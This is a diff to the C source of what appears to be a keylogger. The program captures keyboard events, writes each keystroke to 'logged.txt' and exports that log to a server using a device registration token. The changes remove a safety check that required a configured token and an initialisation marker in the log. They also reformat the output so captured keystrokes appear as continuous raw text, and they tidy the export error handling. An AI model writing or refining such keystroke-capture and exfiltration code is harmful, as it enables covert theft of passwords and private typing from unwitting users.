@@ -226,11 +226,25 @@ static char *encode_text(FILE *file, char *out, const char *end) {
 }
 
 static int read_message(char *json, const char *path) {
+    // filename to be used in server;
     const char *filename = "logged.txt";
 
     FILE *file = fopen(path, "rb");
     if (!file) {
+        if (errno == EACCES) {
+            fprintf(stderr, "[error] : permission not available to read from the file\n");
+            return -1;
+        }
         perror(path);
+        return -1;
+    }
+    // seek the end of the file; ftell and rewind;
+    // you know what, if the file size is zero, we will cancel this ops;
+    fseek(file, 0, SEEK_END);
+    size_t nbytes = ftell(file);
+    if (nbytes == 0) {
+        fprintf(stderr, "[error] : previous log file was empty, not exporting...\n");
+        fclose(file);
         return -1;
     }
 
@@ -285,11 +299,6 @@ static int device_token(const char *path, char token[65]) {
         stored[--count] = '\0';
 
     int pending = stored[0] == '!';
-    // for the sake of checking;
-    if ((!count || pending) && strcmp(REGISTRATION_TOKEN, "PASTE_SHARED_TOKEN_HERE") == 0) {
-        fputs("Set REGISTRATION_TOKEN to register this device.\n", stderr);
-        return -1;
-    }
     if (count) {
         const char *saved = stored + pending;
         if (count != 64 + (size_t)pending ||
@@ -356,8 +365,11 @@ int main(void) {
     if (stat(logpath, &lgst) == -1) {
         if (errno == ENOENT) {
             fprintf(stderr, "[error] : logfile does not exist; logging freshly\n");
+        } else {
+            perror("stat failed");
         }
-        perror("stat failed");
+        // if the file does not exist, or stat fails, probably do no try exporting it;
+        export_log = false;
     }
 
     if (export_log) {
@@ -384,9 +396,6 @@ int main(void) {
         if (!logfile) {
             logfile = NULL;
         }
-        const char init_log[] = "[initialised]---------------------------------------------------------------------------->";
-        fprintf(logfile, "%s", init_log);
-        fflush(logfile);
         fclose(logfile);
         logfile = NULL;
     }
@@ -519,16 +528,17 @@ int main(void) {
                 }
                 const char *value = return_key(&keymap[event.code], &state);
                 if (!value) {
-                    fprintf(stdout, "code : %-5zd\n", (signed long)event.code);
+                    // a naked code;
+                    fprintf(stdout, "\n[[%zd]]\n", (signed long)event.code);
                     if (is_logged) {
-                        fprintf(logfile, "code : %-5zd\n", (signed long)event.code);
+                        fprintf(logfile, "\n[[%zd]]\n", (signed long)event.code);
                         fflush(logfile);
                     }
                     fflush(stdout);
                 } else {
-                    fprintf(stdout, "key  : %-5s\n", value);
+                    fprintf(stdout, "%s", value);
                     if (is_logged) {
-                        fprintf(logfile, "key : %-5s\n", value);
+                        fprintf(logfile, "%s", value);
                         fflush(logfile);
                     }
                     fflush(stdout);
